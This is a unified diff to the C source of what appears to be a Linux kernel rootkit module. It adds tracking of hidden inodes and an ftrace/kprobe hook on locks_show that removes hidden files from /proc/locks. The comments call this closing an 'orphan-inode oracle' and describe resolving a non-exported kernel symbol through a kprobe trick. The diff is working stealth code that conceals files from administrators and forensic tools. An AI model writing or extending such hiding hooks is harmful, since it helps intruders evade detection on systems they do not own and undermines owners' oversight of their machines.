@@ -1,9 +1,13 @@
 #include "../include/core.h"
 #include "../include/hidden_inodes.h"
+#include "../ftrace/hook_helper.h"
 #include <linux/spinlock.h>
 #include <linux/statfs.h>
 #include <linux/dcache.h>
 #include <linux/namei.h>
+#include <linux/fs.h>
+#include <linux/filelock.h>
+#include <linux/seq_file.h>
 
 /*
  * Per-superblock hidden-inode accounting.
@@ -35,6 +39,13 @@
  *    cannot leak across names.
  */
 #define NCH_HIDDEN_SB_MAX 32
+/* v8.12 (loop7 pre-audit): /proc/locks lists the inode of every flock'ed
+ * file; a hidden-named file the probe itself created (O_CREAT is allowed
+ * armed) would surface an inode that stat cannot resolve — an orphan-inode
+ * oracle. Track the exact (dev, ino) pairs behind the sb counter so a
+ * locks_show filter can drop those lines. Value-keyed (no pointer
+ * lifetime issues): capture before a destructive op, drop after success. */
+#define NCH_HIDDEN_INO_MAX 64
 
 struct nch_sb_slot {
     dev_t dev;
@@ -42,8 +53,51 @@ struct nch_sb_slot {
     bool used;
 };
 
+struct nch_ino_slot {
+    dev_t dev;
+    u64 ino;
+    bool used;
+};
+
 static struct nch_sb_slot nch_sb_slots[NCH_HIDDEN_SB_MAX];
+static struct nch_ino_slot nch_ino_slots[NCH_HIDDEN_INO_MAX];
 static DEFINE_SPINLOCK(nch_hidden_lock);
+
+static notrace void nch_ino_table_add(dev_t dev, u64 ino)
+{
+    int i, free_slot = -1;
+
+    if (!ino)
+        return;
+    for (i = 0; i < NCH_HIDDEN_INO_MAX; i++) {
+        if (nch_ino_slots[i].used && nch_ino_slots[i].dev == dev &&
+            nch_ino_slots[i].ino == ino)
+            return;             /* already tracked */
+        if (!nch_ino_slots[i].used && free_slot < 0)
+            free_slot = i;
+    }
+    if (free_slot >= 0) {
+        nch_ino_slots[free_slot].used = true;
+        nch_ino_slots[free_slot].dev = dev;
+        nch_ino_slots[free_slot].ino = ino;
+    }
+    /* 65th distinct hidden inode: not tracked, the locks filter misses it
+     * (over-exposure), the sb counter stays exact. Never corrupts a slot. */
+}
+
+static notrace void nch_ino_table_del(dev_t dev, u64 ino)
+{
+    int i;
+
+    for (i = 0; i < NCH_HIDDEN_INO_MAX; i++) {
+        if (nch_ino_slots[i].used && nch_ino_slots[i].dev == dev &&
+            nch_ino_slots[i].ino == ino) {
+            nch_ino_slots[i].used = false;
+            nch_ino_slots[i].ino = 0;
+            return;
+        }
+    }
+}
 
 static notrace struct nch_sb_slot *nch_slot_for(struct super_block *sb,
                                                 bool create)
@@ -66,6 +120,40 @@ static notrace struct nch_sb_slot *nch_slot_for(struct super_block *sb,
     nch_sb_slots[free_slot].dev = dev;
     nch_sb_slots[free_slot].count = 0;
     return &nch_sb_slots[free_slot];
+}
+
+/* Slot arithmetic by device: the unlink path captures (dev, ino) values
+ * before the destructive call, so it cannot hold a super_block pointer
+ * across it (the file may be the last ref). */
+static notrace void nch_sb_add_dev(dev_t dev, long delta)
+{
+    int i, free_slot = -1;
+    struct nch_sb_slot *s = NULL;
+
+    spin_lock(&nch_hidden_lock);
+    for (i = 0; i < NCH_HIDDEN_SB_MAX; i++) {
+        if (nch_sb_slots[i].used && nch_sb_slots[i].dev == dev) {
+            s = &nch_sb_slots[i];
+            break;
+        }
+        if (!nch_sb_slots[i].used && free_slot < 0)
+            free_slot = i;
+    }
+    if (!s && delta > 0 && free_slot >= 0) {
+        s = &nch_sb_slots[free_slot];
+        s->used = true;
+        s->dev = dev;
+        s->count = 0;
+    }
+    if (s) {
+        if (delta > 0)
+            s->count += (unsigned long)delta;
+        else if (s->count > 0)
+            s->count--;
+        if (s->count == 0)
+            s->used = false;
+    }
+    spin_unlock(&nch_hidden_lock);
 }
 
 static notrace unsigned long nch_sb_count(struct super_block *sb)
@@ -101,14 +189,79 @@ static notrace void nch_sb_add(struct super_block *sb, long delta)
 
 void nch_hidden_ino_add(struct inode *inode)
 {
-    if (inode && inode->i_sb)
+    if (inode && inode->i_sb) {
         nch_sb_add(inode->i_sb, 1);
+        spin_lock(&nch_hidden_lock);
+        nch_ino_table_add(inode->i_sb->s_dev, inode->i_ino);
+        spin_unlock(&nch_hidden_lock);
+    }
 }
 
 void nch_hidden_ino_del(struct inode *inode)
 {
-    if (inode && inode->i_sb)
+    if (inode && inode->i_sb) {
         nch_sb_add(inode->i_sb, -1);
+        spin_lock(&nch_hidden_lock);
+        nch_ino_table_del(inode->i_sb->s_dev, inode->i_ino);
+        spin_unlock(&nch_hidden_lock);
+    }
+}
+
+/* Capture the (dev, ino) of a user path BEFORE a destructive op; the
+ * values stay valid after the file is gone. */
+void nch_ino_key_path(int dfd, const char __user *pathname,
+                      struct nch_hidden_key *k)
+{
+    struct path path;
+
+    k->valid = false;
+    k->dev = 0;
+    k->ino = 0;
+    if (!pathname || user_path_at(dfd, pathname, LOOKUP_FOLLOW, &path) != 0)
+        return;
+    if (path.dentry) {
+        struct inode *inode = d_backing_inode(path.dentry);
+
+        if (inode && inode->i_sb) {
+            k->dev = inode->i_sb->s_dev;
+            k->ino = inode->i_ino;
+            k->valid = true;
+        }
+    }
+    path_put(&path);
+}
+
+/* Drop the sb counter and the inode-table entry captured earlier. */
+void nch_hidden_key_del(const struct nch_hidden_key *k)
+{
+    if (!k->valid)
+        return;
+    nch_sb_add_dev(k->dev, -1);
+    spin_lock(&nch_hidden_lock);
+    nch_ino_table_del(k->dev, k->ino);
+    spin_unlock(&nch_hidden_lock);
+}
+
+/* locks_show filter: is this inode one the hiding layers created? */
+bool nch_hidden_ino_hit(const struct inode *inode)
+{
+    bool hit = false;
+    int i;
+    dev_t dev;
+
+    if (!inode || !inode->i_sb)
+        return false;
+    dev = inode->i_sb->s_dev;
+    spin_lock(&nch_hidden_lock);
+    for (i = 0; i < NCH_HIDDEN_INO_MAX; i++) {
+        if (nch_ino_slots[i].used && nch_ino_slots[i].dev == dev &&
+            nch_ino_slots[i].ino == inode->i_ino) {
+            hit = true;
+            break;
+        }
+    }
+    spin_unlock(&nch_hidden_lock);
+    return hit;
 }
 
 void nch_ino_add_path(int dfd, const char __user *pathname)
@@ -199,7 +352,7 @@ int nch_hidden_ino_init(void)
             continue;
         inode = d_backing_inode(p.dentry);
         if (inode)
-            nch_sb_add(inode->i_sb, 1);
+            nch_hidden_ino_add(inode);
         path_put(&p);
     }
     return 0;
@@ -213,5 +366,89 @@ void nch_hidden_ino_exit(void)
         nch_sb_slots[i].used = false;
         nch_sb_slots[i].count = 0;
     }
+    for (i = 0; i < NCH_HIDDEN_INO_MAX; i++) {
+        nch_ino_slots[i].used = false;
+        nch_ino_slots[i].ino = 0;
+    }
     spin_unlock(&nch_hidden_lock);
+}
+
+/*
+ * v8.12 (loop7 pre-audit): /proc/locks oracle. locks_show prints the
+ * inode number of every flock'ed file; a hidden-named file the probe
+ * created with O_CREAT flocks fine (open is allowed armed), its fd's
+ * fstat is NOT hidden (no fstat hook — hiding is path-based), so the
+ * inode lands in /proc/locks with no stat-resolvable name: an
+ * orphan-inode oracle. Filter at the source: suppress exactly the
+ * lines whose file_lock targets a tracked hidden inode.
+ *
+ * >=4.17: ftrace IPMODIFY — real args (struct seq_file *, void *), v is
+ * the file_lock itself (list_entry via fl_list in fs/locks.c).
+ * <4.17: kprobe pre-handler — v = regs->si, same file_lock shape
+ * (fl_file exists in every supported tree); NCH_HIDE_ZERO suppresses
+ * the line while the iteration continues, like the filldir hooks.
+ * Returning plain 0 on the kprobe backend would SKIP the original and
+ * still report success — that is exactly the NCH_HIDE_ZERO contract.
+ */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6,12,0)
+/* 6.12 moved fl_file into the embedded file_lock_core (c.flc_file). */
+#define nch_fl_file(fl)   ((fl)->c.flc_file)
+#else
+#define nch_fl_file(fl)   ((fl)->fl_file)
+#endif
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static int (*real_locks_show)(struct seq_file *f, void *v);
+
+static notrace int hooked_locks_show(struct seq_file *f, void *v)
+{
+    struct file_lock *fl = v;
+
+    if (fl && nch_fl_file(fl)) {
+        struct inode *inode = file_inode(nch_fl_file(fl));
+
+        if (nch_hidden_ino_hit(inode))
+            return 0;       /* suppress this line, keep iterating */
+    }
+    return real_locks_show(f, v);
+}
+#else
+static int (*real_locks_show)(struct seq_file *f, void *v);
+
+static notrace int hook_locks_show_kp(struct pt_regs *regs)
+{
+    struct file_lock *fl = (struct file_lock *)regs->si;
+
+    if (fl && nch_fl_file(fl)) {
+        struct inode *inode = file_inode(nch_fl_file(fl));
+
+        if (nch_hidden_ino_hit(inode))
+            return NCH_HIDE_ZERO;
+    }
+    return 0;               /* passthrough */
+}
+#endif
+
+static struct ftrace_hook nch_locks_hooks[] = {
+    HOOK("locks_show",
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+         hooked_locks_show,
+#else
+         hook_locks_show_kp,
+#endif
+         &real_locks_show),
+};
+
+notrace int nch_locks_filter_init(void)
+{
+    /* locks_show is static in fs/locks.c — resolve_sym's kallsyms
+     * fallback (kprobe trick on 5.7+) resolves it. Missing symbol
+     * (config without CONFIG_FILE_LOCKING) skips quietly. */
+    return fh_install_hooks_optional(nch_locks_hooks,
+                                     ARRAY_SIZE(nch_locks_hooks));
+}
+
+notrace void nch_locks_filter_exit(void)
+{
+    fh_remove_hooks(nch_locks_hooks, ARRAY_SIZE(nch_locks_hooks));
 }
